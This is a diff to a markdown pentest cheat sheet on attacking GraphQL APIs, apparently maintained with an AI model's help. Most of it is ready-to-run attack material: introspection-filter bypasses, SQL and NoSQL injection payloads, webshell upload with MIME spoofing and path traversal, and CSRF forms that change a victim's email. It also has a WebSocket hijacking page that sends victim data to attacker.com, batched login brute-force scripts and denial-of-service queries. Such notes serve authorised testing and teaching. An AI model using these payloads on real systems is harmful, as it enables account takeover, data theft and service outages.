@@ -4,7 +4,9 @@
 
 ## What is this?
 
-GraphQL API attack techniques — introspection enumeration, batching abuse, injection via queries/mutations, and auth bypass. Single endpoint makes recon and exploitation differ from REST. Pairs with [[API Attacks]], [[Fuzzing]], [[Web Fuzzing]].
+GraphQL API attack techniques — introspection enumeration, batching abuse, injection via queries/mutations, and auth bypass. Single endpoint makes recon and exploitation differ from REST. Concepts (schema, types, resolvers, operations) are in [[Intro to GraphQL]]; pairs with [[API Attacks]], [[Fuzzing]], [[Web Fuzzing]].
+
+> [!note] **Lab-checked 2026-12-21** against a local `graphql-core` 3.2 server (spec-compliant reference implementation): field suggestions, required-argument errors, circular-fragment rejection, `__type`, alias and array batching, form-encoded/GET mutations, a naive introspection regex, plus graphw00f, clairvoyance, graphql-cop and GraphQLmap. Engine-specific behaviour (Apollo, Hasura, Hot Chocolate) varies — fingerprint first.
 
 ---
 
@@ -16,9 +18,9 @@ GraphQL API attack techniques — introspection enumeration, batching abuse, inj
 | [InQL](https://github.com/doyensec/inql) | Burp extension — introspection, schema visualization, automated query generation (BApp Store) |
 | [GraphQL Voyager](https://ivangoncharov.github.io/graphql-voyager/) | Visual schema explorer from introspection JSON |
 | [[Tools/Web/graphw00f\|graphw00f]] | GraphQL fingerprinting — identify engine (Apollo, Hasura, etc.) |
-| [[Tools/Web/clairvoyance\|clairvoyance]] | Schema inference when introspection is disabled (needs a wordlist) |
+| [[Tools/Web/clairvoyance\|clairvoyance]] | Schema inference when introspection is disabled, via field suggestions (built-in wordlist; `-w` to extend) |
 | [[Tools/Web/graphqlmap\|graphqlmap]] | Automated GraphQL exploitation — introspection, injection, dumping |
-| [[Tools/Web/graphql-cop\|graphql-cop]] | Fast security audit — flags introspection, batching, field suggestions, DoS guards |
+| [[Tools/Web/graphql-cop\|graphql-cop]] | Fast security audit — flags introspection, batching, field suggestions, GET/form CSRF, DoS guards (git clone — not on PyPI) |
 | [[Tools/File Transfer/cURL\|curl]] | Manual query/mutation testing |
 
 ---
@@ -38,6 +40,11 @@ curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d
 
 # GET probe (some endpoints accept GET)
 curl -s "http://<target>/graphql?query=%7B__typename%7D"
+
+# Bigger path list: SecLists ships one (endpoint PATHS, not field names)
+ffuf -w /usr/share/seclists/Discovery/Web-Content/graphql.txt -u "http://<target>/FUZZ" \
+  -X POST -H "Content-Type: application/json" -d '{"query":"{__typename}"}' -mr '__typename|"data"'
+# graphw00f's detect mode does the same: python3 main.py -d -t http://<target>
 ```
 
 ---
@@ -97,7 +104,22 @@ curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d
 
 ## Introspection Disabled — Bypass Techniques
 
-When `__schema` is blocked, two approaches remain: `__type` queries (partial introspection) and field suggestion errors.
+When `__schema` is blocked, three approaches remain: dodge a naive filter, `__type` queries (partial introspection), and field suggestion errors.
+
+### Filter bypass — it's often just a regex
+
+Many "introspection disabled" setups are a WAF or middleware regex on the query text, not the engine's own switch. GraphQL treats newlines, spaces and **commas** as insignificant, so the same query can be spelled in ways the regex misses — and the filter may only inspect one transport:
+
+```bash
+# Blocked:   {"query":"{ __schema { queryType { name } } }"}
+curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" \
+  -d '{"query":"{ __schema\n{ queryType { name } } }"}'          # newline before the brace
+curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" \
+  -d '{"query":"{ __schema, { queryType { name } } }"}'           # comma = whitespace in GraphQL
+curl -s "http://<target>/graphql" --get --data-urlencode $'query={ __schema\n{ queryType { name } } }'   # GET path
+# Also: POST as application/x-www-form-urlencoded, or put it in a named operation / fragment
+```
+Lab-verified: against a mock filtering `__schema{` / `__schema {`, all three returned the schema. A real engine-level disable (Apollo `introspection: false`, graphql-core validation rule) doesn't fall to this — move on to suggestions.
 
 ### `__type` Query (Partial Introspection)
 
@@ -122,9 +144,13 @@ done
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{"query":"{ usr { id } }"}'
 # Error: "Did you mean user?" → reveals valid field name
 
-# Clairvoyance — brute-force schema via suggestions (needs a wordlist; URL is positional)
-pip3 install clairvoyance
-clairvoyance -o schema.json -w /usr/share/wordlists/graphql.txt "http://<target>/graphql"
+# Clairvoyance — rebuild the schema from suggestions (URL positional). The built-in wordlist runs with no -w
+pipx install clairvoyance          # or one-shot: uvx clairvoyance ...
+clairvoyance "http://<target>/graphql" -o schema.json
+# Extend with a bigger list — it MUST contain only valid GraphQL names, or clairvoyance aborts with EndpointError:
+grep -E '^[_A-Za-z][_0-9A-Za-z]*$' /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt > gqlnames.txt
+clairvoyance "http://<target>/graphql" -w gqlnames.txt -o schema.json
+# Lab: built-in list found user/users/me + login; the filtered burp list also found postByAuthor + updateEmail
 
 # Manual field guessing
 for field in user users admin getUser allUsers listUsers profile me account; do
@@ -151,7 +177,7 @@ curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d
 ### SQL Injection via GraphQL Arguments
 
 ```bash
-# Inject SQLi in query arguments
+# Inject SQLi in query arguments (string-typed args; an Int!/ID arg may be coerced before it reaches SQL)
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{"query":"{ user(id: \"1 OR 1=1-- -\") { id username email } }"}'
 
 # UNION injection
@@ -163,7 +189,8 @@ curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d
 # Send to sqlmap via Burp request file
 # Save the POST request to a file, mark the injection point with * inside the
 # JSON body (e.g. "id": "1*"), then let -r read the body — do NOT also pass --data:
-sqlmap -r graphql_request.txt --level 5 --risk 3 --batch
+sqlmap -r graphql_request.txt --level 3 --batch
+# --risk 3 adds OR-based payloads that can UPDATE/DELETE every row when the injection lands in a mutation — only with sign-off
 ```
 
 ### NoSQL Injection via GraphQL
@@ -209,14 +236,18 @@ Many GraphQL servers (Apollo + `graphql-upload`, Yoga, Absinthe, gqlgen…) impl
 
 # Upload a webshell — the whole point is the resolver writes it somewhere reachable
 curl -s -X POST "http://<target>/graphql" \
+  -H 'Apollo-Require-Preflight: true' \
   -F operations='{"query":"mutation($file: Upload!){ uploadFile(file: $file){ url filename } }","variables":{"file":null}}' \
   -F map='{"0":["variables.file"]}' \
-  -F 0=@shell.php\;type=image/png
+  -F '0=@shell.php;type=image/png'
+# Apollo Server 4's CSRF prevention rejects multipart requests that carry no non-simple header
+# ("This operation has been blocked as a potential CSRF") — any of Apollo-Require-Preflight /
+# X-Apollo-Operation-Name satisfies it. Harmless to send to other servers.
 # → note the ;type= to spoof MIME past a content-type check; combine with a
 #   double-extension / magic-byte polyglot exactly as in [[File Upload Attacks]].
 ```
 
-> [!tip] **Where GraphQL upload bugs actually bite:** the resolver, not the transport. Test the same weaknesses as a normal upload — unrestricted extension → webshell, **path traversal in the filename** (`-F operations='...{"file":null}...'` with a filename of `../../../var/www/html/shell.php`), and **overwrite** of an existing file. Two GraphQL-specific twists: (1) the `map` can point one uploaded part at **multiple** variable paths (`{"0":["variables.a","variables.b"]}`) — fan-out that some size/count limits miss; (2) if the server fetches from a URL instead of a part (`uploadFromUrl(url:)`), it's [SSRF](#ssrf-via-graphql), not upload. Full upload-bypass matrix: [[File Upload Attacks]].
+> [!tip] **Where GraphQL upload bugs actually bite:** the resolver, not the transport. Test the same weaknesses as a normal upload — unrestricted extension → webshell, **path traversal in the filename** (`-F '0=@shell.php;filename=../../../var/www/html/shell.php'` — curl's `filename=` sets the multipart name independently of the local file), and **overwrite** of an existing file. Two GraphQL-specific twists: (1) the `map` can point one uploaded part at **multiple** variable paths (`{"0":["variables.a","variables.b"]}`) — fan-out that some size/count limits miss; (2) if the server fetches from a URL instead of a part (`uploadFromUrl(url:)`), it's [[#SSRF via GraphQL|SSRF]], not upload. Full upload-bypass matrix: [[File Upload Attacks]].
 
 ---
 
@@ -260,13 +291,22 @@ curl -s "http://<target>/graphql?query=mutation%7BupdateEmail(email%3A%22attacke
 <script>document.forms[0].submit()</script>
 ```
 
-> [!note] Mitigation is to reject non-`application/json` content types and disable GET for mutations — so testing which content types the endpoint tolerates is the first CSRF check.
+**`text/plain` JSON** — a form with `enctype="text/plain"` is still a "simple" request, and a field named `{"query":"…","x":"` with value `"}` serialises as valid JSON. Servers that parse the body as JSON regardless of `Content-Type` accept it:
+
+```html
+<form action="http://<target>/graphql" method="POST" enctype="text/plain">
+  <input name='{"query":"mutation{updateEmail(email:\"attacker@evil.com\"){success}}","x":"' value='"}'>
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+> [!note] Mitigation is to reject non-`application/json` content types and disable GET for mutations — so testing which content types the endpoint tolerates is the first CSRF check. graphql-cop reports all three (GET query, GET mutation, url-encoded POST). The GraphQL-over-HTTP spec forbids mutations over GET, and **Apollo Server 4 blocks simple-request CSRF by default** — older Apollo, express-graphql, graphql-core-based and custom handlers are where this lands. Session-cookie auth is required for it to matter; bearer-token APIs aren't CSRF-able.
 
 ---
 
 ## Cross-Site WebSocket Hijacking (Subscriptions)
 
-Subscriptions run over a WebSocket, and the DoS section above only exhausts them — but a WS handshake is **not** protected by CORS or the JSON-preflight that guards the HTTP endpoint. If the subscription socket authenticates from the **victim's cookies** and the server doesn't validate `Origin`, an attacker page can open the socket *as the victim* and receive their live data cross-origin (**CSWSH**) — the WebSocket cousin of the [CSRF](#csrf-via-graphql) case above.
+Subscriptions run over a WebSocket, and the DoS section above only exhausts them — but a WS handshake is **not** protected by CORS or the JSON-preflight that guards the HTTP endpoint. If the subscription socket authenticates from the **victim's cookies** and the server doesn't validate `Origin`, an attacker page can open the socket *as the victim* and receive their live data cross-origin (**CSWSH**) — the WebSocket cousin of the [[#CSRF via GraphQL|CSRF]] case above.
 
 ```html
 <!-- Attacker page: victim's cookies ride the WS handshake automatically -->
@@ -292,59 +332,58 @@ ws.onmessage = e => fetch("https://attacker.com/x?d=" + btoa(e.data));       // 
 GraphQL allows multiple queries in a single request — useful for brute force/rate limit bypass.
 
 ```bash
-# Batch query (array format) — send 100 login attempts in one request
+# Batch query (array format) — many login attempts in one HTTP request
 python3 << 'EOF'
-import json, requests
+import requests
 
 url = "http://<target>/graphql"
 passwords = ["password", "123456", "admin", "letmein", "qwerty", "P@ssw0rd"]
 
-batch = []
-for i, pwd in enumerate(passwords):
-    batch.append({
-        "query": f'mutation {{ login(username: "admin", password: "{pwd}") {{ token }} }}',
-        "operationName": f"login{i}"
-    })
+# One operation per array element. Pass the password as a VARIABLE (no quoting/escaping problems),
+# and DON'T set operationName unless the operation is actually named — a mismatched name makes
+# the server reject every element ("Unknown operation named 'login0'").
+op = 'mutation($p: String!) { login(username: "admin", password: $p) { token } }'
+batch = [{"query": op, "variables": {"p": p}} for p in passwords]
 
-r = requests.post(url, json=batch, headers={"Content-Type": "application/json"})
-for i, result in enumerate(r.json()):
-    if result.get("data", {}).get("login", {}).get("token"):
-        print(f"[+] Valid password: {passwords[i]}")
-    else:
-        print(f"[-] {passwords[i]}: failed")
+for pwd, res in zip(passwords, requests.post(url, json=batch).json()):
+    tok = ((res.get("data") or {}).get("login") or {}).get("token")      # data/login may be null
+    print(f"[+] {pwd} -> {tok}" if tok else f"[-] {pwd}")
 EOF
 
-# Alias batching (non-array format — works when array batching disabled)
+# Alias batching (one operation, many fields — works when array batching is disabled).
+# login is a MUTATION field: the operation must say `mutation` — a bare `{ … }` is a query and errors
+# with "Cannot query field 'login' on type 'Query'".
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{
-  "query": "{ a: login(username:\"admin\",password:\"password\") { token } b: login(username:\"admin\",password:\"123456\") { token } c: login(username:\"admin\",password:\"admin\") { token } }"
+  "query": "mutation { a: login(username:\"admin\",password:\"password\") { token } b: login(username:\"admin\",password:\"123456\") { token } c: login(username:\"admin\",password:\"admin\") { token } }"
 }'
+
+# Generate an alias batch from a wordlist (json.dumps handles the escaping)
+python3 -c '
+import json,sys
+user=json.dumps("admin"); pw=[l.strip() for l in open(sys.argv[1]) if l.strip()][:500]
+fields=" ".join(f"a{i}: login(username: {user}, password: {json.dumps(p)}) {{ token }}" for i,p in enumerate(pw))
+print(json.dumps({"query": "mutation { " + fields + " }"}))
+' passwords.txt > alias.json
+curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d @alias.json | jq -c '.data | with_entries(select(.value != null))'
 ```
+Lab-verified (both array and alias forms) — the note's earlier `operationName` version failed every element. Same trick defeats per-request rate limits on OTP/2FA mutations: 10,000 aliased `verifyOtp(code:"0000")…` fields in a handful of requests. See [[Broken Auth]].
 
 ---
 
-## Directive Abuse
+## Directives — What They Can and Can't Do
 
-GraphQL's built-in `@include` and `@skip` directives conditionally include fields. This can be abused to access fields that might be filtered or rate-limited when always present.
+`@include(if:)` / `@skip(if:)` only decide whether a field is in the result; they **don't change authorization** — a field the resolver protects stays protected however it's requested. Where directives actually matter:
+
+- **Text-matching filters.** A WAF/middleware that pattern-matches the query string (e.g. blocks the literal `password` field in a fixed shape) can be dodged the same way as the introspection regex above — the field can sit behind `@include(if: $v)`, inside a fragment, or under an alias (`pw: password`). Only worth trying once you've seen a *text* filter block something.
+- **Schema-defined directives are a map of where authz lives.** Introspection lists custom directives (`@auth`, `@hasRole(role: ADMIN)`, `@requiresScope`). Fields or mutations that *lack* the directive their siblings carry are the first BFLA candidates.
+- **Fingerprinting.** Engines accept different directive sets (`@defer`, `@stream`, `@oneOf`, `@specifiedBy`) — graphw00f leans on this.
+- **DoS.** Duplicated / unknown directives cost parse and validation time — see *Directive overload* below.
 
 ```bash
-# @include — conditionally include a field based on a variable
-curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{
-  "query": "query GetUser($showSecret: Boolean!) { user(id: 1) { username password @include(if: $showSecret) apiKey @include(if: $showSecret) } }",
-  "variables": {"showSecret": true}
-}'
-
-# @skip — include field when condition is false
-curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{
-  "query": "query { user(id: 1) { username password @skip(if: false) } }"
-}'
-
-# Inline directive on sensitive mutation — try bypassing server checks that look for specific operation structure
-curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{
-  "query": "mutation { deleteUser(id: 1) @include(if: true) { success } }"
-}'
+# List custom directives (introspection)
+curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" \
+  -d '{"query":"{ __schema { directives { name locations args { name } } } }"}' | jq '.data.__schema.directives[].name'
 ```
-
-> [!tip] Some server-side auth middleware checks the static operation name/structure but not dynamic directive evaluation — directives can alter what fields resolve at runtime, potentially bypassing static analysis.
 
 ---
 
@@ -363,13 +402,19 @@ python3 -c "print('{\"query\":\"{ __typename ' + '@a @b @c @d @e @r @s @a @f @d 
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d @dirbomb.json -o /dev/null -w "time=%{time_total}s size=%{size_download}\n"
 # Compare against a baseline query — a large jump means limit_directives isn't set
 
-# Recursive / circular fragments — expand during query planning
-# (Apollo Router CVE-2025-32032; Hot Chocolate CVE-2026-40324 hit a stack overflow at ~40 KB)
+# Circular fragments — the spec requires rejecting these at validation
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{
   "query": "fragment A on User { ...B } fragment B on User { ...A } { user { ...A } }"
 }'
-# A spec-compliant server rejects this at validation ("Cannot spread fragment A within itself").
-# A hang, 500, or stack-trace instead means the cycle check is missing → DoS primitive.
+# graphql-core: "Cannot spread fragment 'A' within itself via 'B'." (lab-verified)
+# A hang, 500, or stack trace instead means the cycle check is missing → DoS primitive.
+
+# Related real-world bugs are about NESTING and REUSE, not cycles:
+#  - Apollo Router CVE-2025-32032 (fixed 1.61.2 / 2.1.1): deeply nested, reused NAMED fragments blow up
+#    query planning (no planner timeout) — siblings CVE-2025-32034 / -32380 in expansion and validation.
+#  - Hot Chocolate CVE-2026-40324 (fixed 12.22.7 / 13.9.16 / 14.3.1 / 15.1.14): the parser recurses with
+#    no depth limit, so a deeply nested selection/object/list value overflows the stack BEFORE validation
+#    and kills the .NET worker process. Guard check = one moderately deep document, not a crash test.
 
 # Introspection DoS — if server doesn't cache schema resolution
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{"query":"{ __schema { types { fields { type { fields { type { fields { name } } } } } } } }"}'
@@ -415,25 +460,29 @@ EOF
 # Altair / GraphiQL — interactive query UI (if exposed)
 # Check: /graphiql  /playground  /altair  /api/explorer
 
-# graphw00f — fingerprint GraphQL engine (run from the cloned repo)
+# graphw00f — fingerprint GraphQL engine (run from the cloned repo; only needs requests)
 git clone https://github.com/dolevf/graphw00f && cd graphw00f
-python3 main.py -f -t http://<target>/graphql
-# Identifies: Apollo, Hasura, GraphQL-Java, Ariadne, Strawberry, etc.
+python3 main.py -f -t http://<target>/graphql      # fingerprint
+python3 main.py -d -t http://<target>               # detect: find the endpoint first
+# Identifies: Apollo, Hasura, GraphQL-Java, Ariadne, Strawberry, etc. and links the engine's
+# attack-surface matrix. (Lab: graphql-core was reported as Strawberry — same Python core; treat as a hint.)
 
-# Clairvoyance — schema recovery without introspection (URL positional, wordlist required)
-pip3 install clairvoyance
-clairvoyance -o schema.json -w /usr/share/wordlists/graphql.txt http://<target>/graphql
+# Clairvoyance — schema recovery without introspection (URL positional; built-in wordlist)
+pipx install clairvoyance
+clairvoyance http://<target>/graphql -o schema.json
 
-# graphql-cop — security audit tool
-pip3 install graphql-cop
-graphql-cop -t http://<target>/graphql
+# graphql-cop — security audit tool. NOT on PyPI (`pip install graphql-cop` finds nothing) — clone it:
+git clone https://github.com/dolevf/graphql-cop && cd graphql-cop
+python3 -m venv .venv && .venv/bin/pip install -r requirements.txt
+.venv/bin/python graphql-cop.py -t http://<target>/graphql
+# Lab output: flags alias overloading, array batching, directive overloading, field suggestions,
+# GET query + GET mutation + url-encoded POST (CSRF), introspection — each with a severity
 
-# graphqlmap — automated exploitation (introspection, injection, dump)
-git clone https://github.com/swisskyrepo/GraphQLmap && cd GraphQLmap
-python3 graphqlmap.py -u http://<target>/graphql --method POST
-# Interactive shell: type 'help' for commands
-# dump_via_introspection — get full schema
-# dump_via_introspection | jq — pipe to jq for parsing
+# graphqlmap — automated exploitation (introspection, injection, dump). The old graphqlmap.py moved to
+# a package; its setup.py omits `requests`, so inject it:
+pipx install git+https://github.com/swisskyrepo/GraphQLmap && pipx inject graphqlmap requests
+graphqlmap -u http://<target>/graphql --method POST --json      # --json = JSON body (else form-encoded)
+# Interactive shell: help | dump_via_introspection (lists every query/mutation with its args) | exit
 ```
 
 ---
@@ -459,11 +508,17 @@ curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d
 # Fingerprint the engine (determines which bypasses are worth trying)
 python3 main.py -f -t http://<target>/graphql          # graphw00f
 
-# One-shot security audit — introspection, batching, suggestions, missing DoS guards
-graphql-cop -t http://<target>/graphql
+# One-shot security audit — introspection, batching, suggestions, CSRF transports, missing DoS guards
+python3 graphql-cop.py -t http://<target>/graphql      # from the cloned repo
 
-# Introspection disabled? recover the schema from field suggestions
-clairvoyance -o schema.json -w /usr/share/wordlists/graphql.txt "http://<target>/graphql"
+# Introspection blocked? try the regex dodges first
+curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d '{"query":"{ __schema\n{ queryType { name } } }"}'
+
+# Then recover the schema from field suggestions
+clairvoyance "http://<target>/graphql" -o schema.json
+
+# Alias-batched brute force (mutation keyword required)
+curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" -d @alias.json
 
 # Circular-fragment guard check (expect a validation error, not a hang)
 curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" \
@@ -473,5 +528,5 @@ curl -s -X POST "http://<target>/graphql" -H "Content-Type: application/json" \
 ---
 
 *Created: 2026-03-04*
-*Updated: 2026-09-18*
-*Model: claude-opus-4-8*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
